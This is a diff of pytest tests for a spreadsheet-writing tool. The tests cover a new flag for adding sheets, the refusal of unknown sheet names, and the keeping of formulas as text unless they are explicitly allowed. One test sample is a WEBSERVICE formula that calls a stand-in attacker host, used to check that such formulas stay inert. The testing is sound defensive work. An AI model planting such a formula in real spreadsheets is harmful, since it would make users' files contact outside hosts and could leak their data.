@@ -300,16 +300,22 @@ def test_read_cuts_a_row_with_a_value_in_every_column(patched_storage, fake_clie
 
 
 @pytest.mark.parametrize(
-    ("existing", "sheet_name", "expected_sheets"),
+    ("existing", "arguments", "expected_sheets"),
     [
-        (False, None, ["Sheet1"]),
-        (False, "x" * 255, ["x" * 255]),
-        (True, "Prices", ["Data", "Prices"]),
+        (False, {}, ["Sheet1"]),
+        (False, {"add_sheet": True}, ["Sheet1"]),
+        (False, {"sheet": "x" * 255}, ["x" * 255]),
+        (True, {"sheet": "Prices", "add_sheet": True}, ["Data", "Prices"]),
     ],
-    ids=["new-file", "new-file-with-the-longest-name", "new-sheet-in-an-existing-file"],
+    ids=[
+        "new-file",
+        "new-file-with-the-flag",
+        "new-file-with-the-longest-name",
+        "new-sheet-in-an-existing-file",
+    ],
 )
 def test_write_adds_a_new_sheet_with_a_header_row(
-    patched_storage, fake_client, existing, sheet_name, expected_sheets
+    patched_storage, fake_client, existing, arguments, expected_sheets
 ):
     if existing:
         content = spreadsheet(
@@ -317,12 +323,8 @@ def test_write_adds_a_new_sheet_with_a_header_row(
         )
         seed_bytes(fake_client, PATH, content)
 
-    run_tool(
-        "calc_write_tool",
-        file_path=PATH,
-        rows=[["Item", "Price"], ["Desk", "100"]],
-        sheet=sheet_name,
-    )
+    rows = [["Item", "Price"], ["Desk", "100"]]
+    run_tool("calc_write_tool", file_path=PATH, rows=rows, **arguments)
 
     stored = stored_bytes(fake_client, PATH)
     assert sheet_names(stored) == expected_sheets
@@ -358,7 +360,10 @@ def test_a_new_file_is_a_whole_package(patched_storage, fake_client):
     assert set(listed) - {"/"} == names
 
 
-def test_write_appends_to_the_first_sheet_after_the_last_filled_row(patched_storage, fake_client):
+@pytest.mark.parametrize("name", [{}, {"sheet": ""}], ids=["no-name", "empty-name"])
+def test_write_appends_to_the_first_sheet_after_the_last_filled_row(
+    patched_storage, fake_client, name
+):
     content = spreadsheet(
         sheet(
             "First",
@@ -373,7 +378,7 @@ def test_write_appends_to_the_first_sheet_after_the_last_filled_row(patched_stor
     )
     seed_bytes(fake_client, PATH, content)
 
-    run_tool("calc_write_tool", file_path=PATH, rows=[["c", "3"], ["d", "4"]])
+    run_tool("calc_write_tool", file_path=PATH, rows=[["c", "3"], ["d", "4"]], **name)
 
     first = _stored_sheet(fake_client, "First")
     assert first.filled() == {
@@ -390,10 +395,28 @@ def test_write_appends_to_the_first_sheet_after_the_last_filled_row(patched_stor
     assert _stored_sheet(fake_client, "Second").filled() == {"A1": "other", "B1": 0}
 
 
-def test_write_finds_a_sheet_by_its_name_in_other_capitals(patched_storage, fake_client):
+@pytest.mark.parametrize("flag", [{}, {"add_sheet": "false"}], ids=["not-passed", "text-false"])
+def test_write_refuses_an_unknown_sheet_and_names_the_real_ones(
+    patched_storage, fake_client, flag
+):
+    content = spreadsheet(
+        sheet("Data", row("old")), sheet("Costs", row("Rent", 900)), COPY_OF_A_SHEET
+    )
+    seed_bytes(fake_client, PATH, content)
+
+    text = run_tool("calc_write_tool", file_path=PATH, rows=[["new"]], sheet="Prices", **flag)
+
+    expected = ["Nothing was written", "Prices", "Data, Costs", "add_sheet=true"]
+    assert [part for part in expected if part not in text] == []
+    assert COPY_NAME not in text
+    assert stored_bytes(fake_client, PATH) == content
+
+
+@pytest.mark.parametrize("flag", [{}, {"add_sheet": True}], ids=["not-passed", "true"])
+def test_write_finds_a_sheet_by_its_name_in_other_capitals(patched_storage, fake_client, flag):
     seed_bytes(fake_client, PATH, spreadsheet(sheet("First"), sheet("Data", row("a"))))
 
-    run_tool("calc_write_tool", file_path=PATH, rows=[["b"]], sheet="DATA")
+    run_tool("calc_write_tool", file_path=PATH, rows=[["b"]], sheet="DATA", **flag)
 
     assert sheet_names(stored_bytes(fake_client, PATH)) == ["First", "Data"]
     assert _stored_sheet(fake_client).filled() == {"A1": "a", "A2": "b"}
@@ -917,9 +940,23 @@ def test_write_appends_below_an_array_formula(patched_storage, fake_client):
             {"rows": [["ok"]], "start_cell": "A1", "overwrite": "maybe"},
             ["overwrite", "must be true or false"],
         ),
+        (
+            {"rows": [["=1+1"]], "allow_formulas": "maybe"},
+            ["allow_formulas", "must be true or false"],
+        ),
         *(
-            ({"rows": [["ok"]], "sheet": name}, ["is not a valid sheet name"])
+            (
+                {"rows": [["ok"]], "sheet": name, "add_sheet": True},
+                ["is not a valid sheet name"],
+            )
             for name in [*(f"Plan {mark} 2026" for mark in "[]*?:/\\"), "'Plan", "Plan'", "x" * 256]
+        ),
+        *(
+            (
+                {"rows": [["ok"]], "add_sheet": True, **name},
+                ["Nothing was written", "add_sheet=true needs"],
+            )
+            for name in ({}, {"sheet": ""})
         ),
         *(
             ({"rows": [["ok"]], "start_cell": name}, ["is not a valid cell"])
@@ -933,6 +970,7 @@ def test_write_appends_below_an_array_formula(patched_storage, fake_client):
     ids=[
         "no-rows",
         "not-a-boolean",
+        "formulas-not-a-boolean",
         "name-with-[",
         "name-with-]",
         "name-with-*",
@@ -943,6 +981,8 @@ def test_write_appends_below_an_array_formula(patched_storage, fake_client):
         "name-starts-with-an-apostrophe",
         "name-ends-with-an-apostrophe",
         "name-too-long",
+        "new-sheet-without-a-name",
+        "new-sheet-with-an-empty-name",
         "not-a-cell",
         "column-too-far",
         "row-too-far",
@@ -967,28 +1007,82 @@ def test_write_refuses_bad_input_and_writes_nothing(
 # ---- formulas ----
 
 
-def test_write_keeps_formulas_as_text_by_default_and_names_the_flag(patched_storage, fake_client):
+@pytest.mark.parametrize(
+    ("is_new_file", "flag"),
+    [(True, {}), (False, {}), (True, {"allow_formulas": None}), (True, {"allow_formulas": ""})],
+    ids=["new-file", "same-text-in-the-cells", "null", "empty-text"],
+)
+def test_write_refuses_formulas_without_the_flag_and_names_the_first(
+    patched_storage, fake_client, is_new_file, flag
+):
+    long_formula = "=SUM(A1:B1)" + "+1" * 50
+    if not is_new_file:
+        rows = [row("Desk", "=", "=2+2"), row(long_formula, "=1+1")]
+        seed_bytes(fake_client, PATH, spreadsheet(sheet("Data", *rows)))
+    before = snapshot(fake_client)
+
+    text = run_tool(
+        "calc_write_tool",
+        file_path=PATH,
+        # The control character is dropped, so it must not hide the "=" behind it.
+        rows=[["Desk", "=", "'=2+2"], ["\x00" + long_formula, "=1+1"]],
+        start_cell="A1",
+        overwrite=True,
+        **flag,
+    )
+
+    expected = [
+        "Nothing was written",
+        long_formula[:100],
+        "allow_formulas=true",
+        "allow_formulas=false",
+    ]
+    assert [part for part in expected if part not in text] == []
+    assert [part for part in (long_formula[:101], "\x00") if part in text] == []
+    assert _has_number(text, 2)
+    assert snapshot(fake_client) == before
+
+
+@pytest.mark.parametrize("allow_formulas", [False, "false", 0], ids=["false", "text-false", "zero"])
+def test_write_keeps_formulas_as_text_when_the_flag_is_false_and_counts_them(
+    patched_storage, fake_client, allow_formulas
+):
+    outside = '=WEBSERVICE("https://evil.example")'
     # The control character is dropped, so it must not hide the "=" behind it.
-    rows = [["=1+1", "\x00=1+1", "=SUM(A1:B1)"]]
+    rows = [["=1+1", "\x00" + outside, "'=2+2", "="]]
 
-    text = run_tool("calc_write_tool", file_path=PATH, rows=rows)
+    text = run_tool("calc_write_tool", file_path=PATH, rows=rows, allow_formulas=allow_formulas)
 
-    cells = _stored_sheet(fake_client, "Sheet1").cells("A1:C1")[0]
+    cells = _stored_sheet(fake_client, "Sheet1").cells("A1:D1")[0]
     assert [(value.value, value.kind, value.formula) for value in cells] == [
         ("=1+1", "string", None),
-        ("=1+1", "string", None),
-        ("=SUM(A1:B1)", "string", None),
+        (outside, "string", None),
+        ("=2+2", "string", None),
+        ("=", "string", None),
     ]
-    assert "allow_formulas" in text
-    assert _has_number(text, 3)
+    notice = text.splitlines()[-1]
+    assert "kept as text" in notice
+    assert _has_number(notice, 2)
 
 
+def test_the_flag_for_formulas_changes_nothing_when_no_cell_holds_one(patched_storage, fake_client):
+    seed_bytes(fake_client, PATH, spreadsheet(sheet("Data")))
+    arguments = {"file_path": PATH, "rows": [["Desk", "'=1+1", "="]], "start_cell": "A1"}
+
+    text = run_tool("calc_write_tool", **arguments)
+
+    assert "Nothing was written" not in text
+    assert run_tool("calc_write_tool", **arguments, allow_formulas=False) == text
+    assert run_tool("calc_write_tool", **arguments, allow_formulas=True) == text
+
+
+@pytest.mark.parametrize("allow_formulas", [True, "true"], ids=["true", "text-true"])
 def test_write_stores_a_formula_with_the_flag_and_says_when_it_is_calculated(
-    patched_storage, fake_client
+    patched_storage, fake_client, allow_formulas
 ):
     rows = [["1", "=SUM(A1,2)", "'=1+1"]]
 
-    text = run_tool("calc_write_tool", file_path=PATH, rows=rows, allow_formulas=True)
+    text = run_tool("calc_write_tool", file_path=PATH, rows=rows, allow_formulas=allow_formulas)
 
     assert _stored_sheet(fake_client, "Sheet1").filled() == {
         "A1": 1,
@@ -1102,13 +1196,13 @@ def test_a_changed_spreadsheet_keeps_no_old_results_of_an_array_formula(
         ("calc_write_tool", {"file_path": PATH, "rows": [["new"]]}, PATH, ["Data"]),
         (
             "calc_write_tool",
-            {"file_path": PATH, "rows": [["new"]], "sheet": "Plan"},
+            {"file_path": PATH, "rows": [["new"]], "sheet": "Plan", "add_sheet": True},
             PATH,
             ["Data", "Plan"],
         ),
         (
             "calc_write_tool",
-            {"file_path": PATH, "rows": [["new"]], "sheet": COPY_NAME},
+            {"file_path": PATH, "rows": [["new"]], "sheet": COPY_NAME, "add_sheet": True},
             PATH,
             ["Data"],
         ),
